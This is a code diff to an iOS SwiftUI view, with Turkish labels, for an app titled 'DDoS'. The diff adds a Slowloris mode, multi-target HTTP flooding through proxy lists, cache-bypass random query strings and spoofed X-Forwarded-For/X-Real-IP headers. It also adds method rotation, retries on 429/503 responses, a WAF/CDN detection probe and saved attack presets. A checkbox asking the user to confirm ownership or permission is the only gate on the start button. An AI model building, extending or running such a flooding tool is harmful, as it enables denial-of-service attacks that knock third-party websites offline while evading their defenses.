@@ -1,10 +1,13 @@
 // Sources/Proxy/ProxDDoSView.swift
 import SwiftUI
+import Charts
+import UIKit
 
 struct ProxDDoSView: View {
     @StateObject private var store = ProxyStore()
     @StateObject private var engine = DDoSEngine()
 
+    @State private var mode: AttackMode = .httpFlood
     @State private var target = "https://"
     @State private var method = "GET"
     @State private var profile: AttackProfile = .browser
@@ -12,44 +15,69 @@ struct ProxDDoSView: View {
     @State private var bodyText = ""
     @State private var concurrency: Double = 64
     @State private var duration: Double = 60
+    @State private var warmupSeconds: Double = 10
     @State private var randomizePath = true
     @State private var adaptive = true
+    @State private var skipBody = true
     @State private var rateLimitOn = false
     @State private var rateLimitRPS: Double = 500
     @State private var autoStopOn = false
     @State private var autoStopFailures: Double = 100
+    @State private var autoRecoveryOn = false
     @State private var methodRotation = false
     @State private var headerRealism = true
+    @State private var retryMax: Double = 2
     @State private var wordlistText = ""
+    @State private var slowCount: Double = 200
+    @State private var slowKeepAlive: Double = 10
     @State private var showProxy = false
     @State private var showHealth = false
     @State private var showLogs = false
+    @State private var showChart = true
+    @State private var shareURL: URL?
     @State private var err: String?
+    @State private var preflight: PreflightInfo?
+    @State private var preflighting = false
+    @State private var consent = false
+    @State private var presets: [AttackPreset] = PresetStore.load()
+    @State private var presetName = ""
 
     private let methods = ["GET", "POST", "PUT", "DELETE", "HEAD", "PATCH", "OPTIONS"]
 
     var body: some View {
         NavigationStack {
             Form {
+                modeSection
                 targetSection
-                profileSection
-                headerSection
+                preflightSection
+                if mode == .httpFlood {
+                    profileSection
+                    headerSection
+                }
                 paramsSection
-                advancedSection
+                if mode == .httpFlood {
+                    advancedSection
+                } else {
+                    slowlorisSection
+                }
+                presetSection
                 proxySection
                 liveSection
+                if showChart { chartSection }
                 if showLogs { logSection }
+                consentSection
                 actionSection
             }
             .navigationTitle("DDoS")
             .toolbar {
                 ToolbarItemGroup(placement: .topBarTrailing) {
+                    Button { showChart.toggle() } label: {
+                        Image(systemName: "chart.xyaxis.line")
+                    }
                     Button { showHealth = true } label: {
                         Image(systemName: "chart.bar.xaxis")
                     }
-                    Button {
-                        showLogs.toggle(); engine.setPublishLogs(showLogs)
-                    } label: {
+                    Button { showLogs.toggle(); engine.setPublishLogs(showLogs) } label: {
                         Image(systemName: showLogs
                               ? "list.bullet.rectangle.fill"
                               : "list.bullet.rectangle")
@@ -58,6 +86,10 @@ struct ProxDDoSView: View {
             }
             .sheet(isPresented: $showProxy) { ProxyEditorView(store: store) }
             .sheet(isPresented: $showHealth) { HealthView(store: store) }
+            .sheet(item: Binding(get: { shareURL.map { ShareItem(url: $0) } },
+                                 set: { if $0 == nil { shareURL = nil } })) { item in
+                ShareSheet(url: item.url)
+            }
             .alert("Hata", isPresented: Binding(get: { err != nil },
                                                 set: { if !$0 { err = nil } })) {
                 Button("Tamam", role: .cancel) {}
@@ -74,14 +106,52 @@ struct ProxDDoSView: View {
         }
     }
 
+    @ViewBuilder private var modeSection: some View {
+        Section("Mod") {
+            Picker("Mod", selection: $mode) {
+                ForEach(AttackMode.allCases) { Text($0.rawValue).tag($0) }
+            }.pickerStyle(.segmented)
+        }
+    }
+
     @ViewBuilder private var targetSection: some View {
         Section("Hedef") {
-            TextField("https://ornek.com veya http://IP:port", text: $target)
+            TextField("https://ornek.com — virgülle çoklu", text: $target, axis: .vertical)
                 .textInputAutocapitalization(.never)
                 .autocorrectionDisabled()
                 .keyboardType(.URL)
-            Picker("Method", selection: $method) {
-                ForEach(methods, id: \.self) { Text($0) }
+                .lineLimit(1...4)
+            if mode == .httpFlood {
+                Picker("Method", selection: $method) {
+                    ForEach(methods, id: \.self) { Text($0) }
+                }
+            }
+        }
+    }
+
+    @ViewBuilder private var preflightSection: some View {
+        Section("Analiz") {
+            Button {
+                runPreflight()
+            } label: {
+                HStack {
+                    if preflighting { ProgressView().controlSize(.small) }
+                    Text(preflighting ? "Analiz ediliyor..." : "Hedefi analiz et (WAF/CDN)")
+                    Spacer()
+                    if let p = preflight {
+                        Text(p.cdn ?? (p.status.map { "HTTP \($0)" } ?? "-"))
+                            .foregroundStyle(.secondary)
+                    }
+                }
+            }
+            .disabled(preflighting)
+            if let p = preflight {
+                VStack(alignment: .leading, spacing: 4) {
+                    if let e = p.error { Text(e).font(.caption2).foregroundStyle(.red) }
+                    if let s = p.server { Text("Server: \(s)").font(.caption2) }
+                    if let c = p.cdn { Text("CDN/WAF: \(c)").font(.caption2).foregroundStyle(.orange) }
+                    Text("Toplam: \(p.totalMs) ms").font(.caption2).foregroundStyle(.secondary)
+                }
             }
         }
     }
@@ -113,19 +183,28 @@ struct ProxDDoSView: View {
 
     @ViewBuilder private var paramsSection: some View {
         Section("Parametreler") {
-            HStack { Text("Eşzamanlılık"); Spacer(); Text("\(Int(concurrency))").monospacedDigit() }
-            Slider(value: $concurrency, in: 1...512, step: 1)
+            if mode == .httpFlood {
+                HStack { Text("Eşzamanlılık"); Spacer(); Text("\(Int(concurrency))").monospacedDigit() }
+                Slider(value: $concurrency, in: 1...512, step: 1)
+            }
             HStack { Text("Süre"); Spacer(); Text("\(Int(duration)) sn").monospacedDigit() }
             Slider(value: $duration, in: 5...600, step: 5)
+            if mode == .httpFlood {
+                HStack { Text("Warmup"); Spacer(); Text("\(Int(warmupSeconds)) sn").monospacedDigit() }
+                Slider(value: $warmupSeconds, in: 0...60, step: 1)
+            }
         }
     }
 
     @ViewBuilder private var advancedSection: some View {
         Section("Gelişmiş") {
             Toggle("Adaptif eşzamanlılık (AIMD)", isOn: $adaptive)
+            Toggle("Yanıt gövdesini atla (sadece header)", isOn: $skipBody)
             Toggle("Cache bypass (rastgele query)", isOn: $randomizePath)
             Toggle("Method rotasyonu", isOn: $methodRotation)
             Toggle("Header realizmi (XFF/X-Real-IP)", isOn: $headerRealism)
+            HStack { Text("Retry (429/503)"); Spacer(); Text("\(Int(retryMax))").monospacedDigit() }
+            Slider(value: $retryMax, in: 0...5, step: 1)
             Toggle("Rate limit", isOn: $rateLimitOn)
             if rateLimitOn {
                 HStack { Text("RPS"); Spacer(); Text("\(Int(rateLimitRPS))").monospacedDigit() }
@@ -136,13 +215,52 @@ struct ProxDDoSView: View {
                 HStack { Text("Eşik"); Spacer(); Text("\(Int(autoStopFailures))").monospacedDigit() }
                 Slider(value: $autoStopFailures, in: 10...2000, step: 10)
             }
+            Toggle("Auto-recovery durdur (hedef toparlanınca)", isOn: $autoRecoveryOn)
             VStack(alignment: .leading, spacing: 4) {
-                Text("Path wordlist (satır satır, opsiyonel)").font(.caption)
+                Text("Path wordlist (satır satır)").font(.caption)
                 TextEditor(text: $wordlistText)
                     .frame(minHeight: 60)
                     .font(.system(.footnote, design: .monospaced))
                     .textInputAutocapitalization(.never)
                     .autocorrectionDisabled()
+            }
+        }
+    }
+
+    @ViewBuilder private var slowlorisSection: some View {
+        Section("Slowloris") {
+            HStack { Text("Bağlantı sayısı"); Spacer(); Text("\(Int(slowCount))").monospacedDigit() }
+            Slider(value: $slowCount, in: 10...2000, step: 10)
+            HStack { Text("Keep-alive"); Spacer(); Text("\(Int(slowKeepAlive)) sn").monospacedDigit() }
+            Slider(value: $slowKeepAlive, in: 2...60, step: 1)
+            Text("Yarım açık bağlantılar header'ları yavaşça gönderir; sunucu worker'larını tıkar. Proxy kullanılmaz.")
+                .font(.caption2).foregroundStyle(.secondary)
+        }
+    }
+
+    @ViewBuilder private var presetSection: some View {
+        Section("Presetler") {
+            if !presets.isEmpty {
+                ForEach(presets) { p in
+                    HStack {
+                        Button { load(p) } label: {
+                            VStack(alignment: .leading, spacing: 2) {
+                                Text(p.name).font(.subheadline)
+                                Text("\(p.mode) · \(p.method) · \(Int(p.concurrency))x\(Int(p.duration))s")
+                                    .font(.caption2).foregroundStyle(.secondary)
+                            }
+                        }
+                        Spacer()
+                        Button(role: .destructive) {
+                            remove(p)
+                        } label: { Image(systemName: "trash") }
+                    }
+                }
+            }
+            HStack {
+                TextField("Preset adı", text: $presetName)
+                Button("Kaydet") { savePreset() }
+                    .disabled(presetName.trimmingCharacters(in: .whitespaces).isEmpty)
             }
         }
     }
@@ -156,6 +274,10 @@ struct ProxDDoSView: View {
                     Text(proxySubtitle).foregroundStyle(.secondary)
                 }
             }
+            if store.socksAuthWarnings > 0 {
+                Text("\(store.socksAuthWarnings) SOCKS5 proxy kimlik bilgisi içeriyor — iOS CFNetwork bunu desteklemez; IP-whitelist gerekir.")
+                    .font(.caption2).foregroundStyle(.orange)
+            }
         }
     }
 
@@ -167,6 +289,7 @@ struct ProxDDoSView: View {
 
     @ViewBuilder private var liveSection: some View {
         Section("Canlı") {
+            if engine.warmupPhase { Text("Warmup...").font(.caption2).foregroundStyle(.orange) }
             row("Gönderilen", "\(engine.stats.sent)")
             row("Başarılı", "\(engine.stats.success)")
             row("Başarısız", "\(engine.stats.failed)")
@@ -176,10 +299,34 @@ struct ProxDDoSView: View {
             row("Eşzamanlılık", "\(engine.stats.currentConcurrency)")
             row("p50 / p95 / p99",
                 "\(engine.stats.p50) / \(engine.stats.p95) / \(engine.stats.p99) ms")
+            if mode == .slowloris { row("Aktif bağlantı", "\(engine.slowlorisActive)") }
             if !engine.errors.isEmpty {
                 let list = engine.errors.map { "\($0.key.rawValue): \($0.value)" }
                     .sorted().joined(separator: "  ")
                 Text(list).font(.caption2).foregroundStyle(.secondary)
+            }
+        }
+    }
+
+    @ViewBuilder private var chartSection: some View {
+        Section("Grafik") {
+            if engine.series.isEmpty {
+                Text("Veri bekleniyor...").font(.caption).foregroundStyle(.secondary)
+            } else {
+                Chart {
+                    ForEach(Array(engine.series.enumerated()), id: \.offset) { i, p in
+                        LineMark(x: .value("t", i), y: .value("RPS", p.1))
+                            .foregroundStyle(.green)
+                    }
+                }
+                .frame(height: 90)
+                Chart {
+                    ForEach(Array(engine.series.enumerated()), id: \.offset) { i, p in
+                        LineMark(x: .value("t", i), y: .value("Err", p.2 * 100))
+                            .foregroundStyle(.red)
+                    }
+                }
+                .frame(height: 50)
             }
         }
     }
@@ -209,9 +356,18 @@ struct ProxDDoSView: View {
             VStack(alignment: .leading, spacing: 2) {
                 Text("\(e.method) \(e.path)")
                     .font(.system(.caption, design: .monospaced)).lineLimit(1)
-                Text("\(e.proxy) · \(e.status) · \(e.ms)ms · \(e.bytes)B\(e.error.map { " · \($0)" } ?? "")")
+                Text("\(e.proxy) · \(e.status) · \(e.ms)ms · \(e.bytes)B\(e.httpVersion.map { " · \($0)" } ?? "")\(e.error.map { " · \($0)" } ?? "")")
                     .font(.system(.caption2, design: .monospaced))
                     .foregroundStyle(.secondary).lineLimit(1)
+            }
+        }
+    }
+
+    @ViewBuilder private var consentSection: some View {
+        Section {
+            Toggle(isOn: $consent) {
+                Text("Hedefin sahibi olduğumu veya yazılı izin aldığımı onaylıyorum.")
+                    .font(.caption)
             }
         }
     }
@@ -223,6 +379,18 @@ struct ProxDDoSView: View {
             }
             .frame(maxWidth: .infinity)
             .foregroundStyle(engine.running ? .red : .green)
+            .disabled(!engine.running && !consent)
+            if !engine.running, engine.stats.sent > 0 {
+                Button("Raporu paylaş") {
+                    if let data = engine.makeReport() {
+                        let url = FileManager.default.temporaryDirectory
+                            .appendingPathComponent("ddos-report.json")
+                        try? data.write(to: url)
+                        shareURL = url
+                    }
+                }
+                .frame(maxWidth: .infinity)
+            }
         }
     }
 
@@ -230,33 +398,127 @@ struct ProxDDoSView: View {
         HStack { Text(k); Spacer(); Text(v).monospacedDigit() }
     }
 
-    private func start() {
-        guard let comps = URLComponents(string: target.trimmingCharacters(in: .whitespaces)),
-              let scheme = comps.scheme?.lowercased(),
-              scheme == "http" || scheme == "https",
-              let host = comps.host, !host.isEmpty,
-              let url = comps.url else {
-            err = "Geçerli http/https URL gir."; return
+    private func runPreflight() {
+        guard let first = target.split(separator: ",").first,
+              let url = URL(string: first.trimmingCharacters(in: .whitespaces)),
+              url.host != nil else {
+            err = "Önce geçerli bir URL gir."; return
         }
-        let rotate = methodRotation
-            ? methods.filter { $0 != "GET" || method == "GET" } : []
-        var opts = DDoSEngine.Options(
-            url: url, method: method,
+        preflighting = true
+        preflight = nil
+        Task {
+            let info = await Preflight.analyze(url: url)
+            await MainActor.run {
+                preflight = info
+                preflighting = false
+            }
+        }
+    }
+
+    private func start() {
+        let parts = target.split(whereSeparator: { $0 == "," || $0 == "\n" })
+            .map { $0.trimmingCharacters(in: .whitespaces) }
+            .filter { !$0.isEmpty }
+        var urls: [URL] = []
+        for p in parts {
+            guard let comps = URLComponents(string: p),
+                  let scheme = comps.scheme?.lowercased(),
+                  scheme == "http" || scheme == "https",
+                  let host = comps.host, !host.isEmpty,
+                  let url = comps.url else {
+                err = "Geçersiz URL: \(p)"; return
+            }
+            urls.append(url)
+        }
+        guard !urls.isEmpty else { err = "Hedef gir."; return }
+
+        let rotate = methodRotation ? methods : []
+        let opts = DDoSEngine.Options(
+            mode: mode,
+            targets: urls,
+            method: method,
             headers: parseHeaders(headersText),
             body: bodyText.isEmpty ? nil : bodyText.data(using: .utf8),
             concurrency: Int(concurrency),
             duration: duration,
+            warmupSeconds: mode == .httpFlood ? warmupSeconds : 0,
             randomizePath: randomizePath,
             adaptiveConcurrency: adaptive,
             rateLimitRPS: rateLimitOn ? rateLimitRPS : 0,
             autoStopAfterFailures: autoStopOn ? Int(autoStopFailures) : 0,
+            autoRecovery: autoRecoveryOn,
             rotateMethods: rotate,
             randomizeHeaderValues: headerRealism,
+            skipBody: skipBody,
+            retryMax: Int(retryMax),
             pathWordlist: wordlistText.split(whereSeparator: { $0 == "\n" || $0 == "\r" })
                 .map { String($0).trimmingCharacters(in: .whitespaces) }
-                .filter { !$0.isEmpty })
-        opts.method = method
+                .filter { !$0.isEmpty },
+            slowlorisCount: Int(slowCount),
+            slowlorisKeepAlive: slowKeepAlive)
         engine.start(options: opts)
+    }
+
+    private func savePreset() {
+        let p = AttackPreset(
+            name: presetName.trimmingCharacters(in: .whitespaces),
+            mode: mode.rawValue,
+            target: target,
+            method: method,
+            profile: profile.rawValue,
+            headersText: headersText,
+            bodyText: bodyText,
+            concurrency: concurrency,
+            duration: duration,
+            warmupSeconds: warmupSeconds,
+            randomizePath: randomizePath,
+            adaptive: adaptive,
+            skipBody: skipBody,
+            rateLimitOn: rateLimitOn,
+            rateLimitRPS: rateLimitRPS,
+            autoStopOn: autoStopOn,
+            autoStopFailures: autoStopFailures,
+            methodRotation: methodRotation,
+            headerRealism: headerRealism,
+            retryMax: retryMax,
+            wordlist: wordlistText,
+            slowCount: slowCount,
+            slowKeepAlive: slowKeepAlive,
+            autoRecoveryOn: autoRecoveryOn)
+        presets.append(p)
+        PresetStore.save(presets)
+        presetName = ""
+    }
+
+    private func load(_ p: AttackPreset) {
+        mode = AttackMode(rawValue: p.mode) ?? .httpFlood
+        target = p.target
+        method = p.method
+        profile = AttackProfile(rawValue: p.profile) ?? .browser
+        headersText = p.headersText
+        bodyText = p.bodyText
+        concurrency = p.concurrency
+        duration = p.duration
+        warmupSeconds = p.warmupSeconds
+        randomizePath = p.randomizePath
+        adaptive = p.adaptive
+        skipBody = p.skipBody
+        rateLimitOn = p.rateLimitOn
+        rateLimitRPS = p.rateLimitRPS
+        autoStopOn = p.autoStopOn
+        autoStopFailures = p.autoStopFailures
+        methodRotation = p.methodRotation
+        headerRealism = p.headerRealism
+        retryMax = p.retryMax
+        wordlistText = p.wordlist
+        slowCount = p.slowCount
+        slowKeepAlive = p.slowKeepAlive
+        autoRecoveryOn = p.autoRecoveryOn
+    }
+
+    private func remove(_ p: AttackPreset) {
+        presets.removeAll { $0.id == p.id }
+        PresetStore.save(presets)
     }
 
     private func headersString(_ h: [String: String]) -> String {
@@ -275,6 +537,19 @@ struct ProxDDoSView: View {
         }
         return out
     }
+}
+
+private struct ShareItem: Identifiable {
+    let id = UUID()
+    let url: URL
+}
+
+struct ShareSheet: UIViewControllerRepresentable {
+    let url: URL
+    func makeUIViewController(context: Context) -> UIActivityViewController {
+        UIActivityViewController(activityItems: [url], applicationActivities: nil)
+    }
+    func updateUIViewController(_ uiViewController: UIActivityViewController, context: Context) {}
 }
 
 struct ProxyEditorView: View {
